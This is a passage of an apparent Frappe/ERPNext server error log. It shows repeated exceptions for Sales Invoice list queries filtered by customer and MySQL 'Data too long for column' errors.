+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:30:45,801 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:32:01,679 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:32:01,691 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:32:01,698 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:32:01,703 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:32:01,708 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:32:01,716 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:32:01,722 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:35:45,725 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:41:39,206 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:46:38,757 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:48:11,716 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:48:11,732 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:48:11,738 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:51:31,451 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:56:29,177 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 13:00:05,328 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:00:05,338 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:01:38,754 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 13:06:38,959 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 13:11:25,420 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 13:11:30,362 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'page': '{"name":"Account Manager","title":"Account Manager","public":1}', 'cmd': 'frappe.desk.desktop.get_desktop_page'}
+2026-04-08 13:16:04,939 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:16:04,948 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:16:04,953 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:16:04,957 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:25:56,182 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 13:29:40,412 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","RAVIRAJ TRADERS"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 13:29:41,062 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","RAVIRAJ TRADERS"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-08 14:14:06,237 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 14:41:11,163 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 18:24:03,114 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 18:54:22,022 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 22:46:20,283 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 22:46:56,072 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-09 00:28:16,363 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-09 01:41:29,836 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-09 02:20:28,863 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-09 05:57:11,733 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'RAMJI TRADERS-AGRA-00095', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-09 05:57:12,539 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","RAMJI TRADERS-AGRA"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-09 05:57:13,050 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","RAMJI TRADERS-AGRA"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-09 06:05:03,477 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 06:05:03,488 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 06:05:03,494 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 06:07:21,418 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","RAMJI TRADERS-AGRA"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-09 06:16:04,856 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-09 09:05:17,733 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-09 09:18:06,342 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'DEEPAK-01884', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-09 09:18:06,340 ERROR frappe New Exception collected in error log
+Site: newbgnon
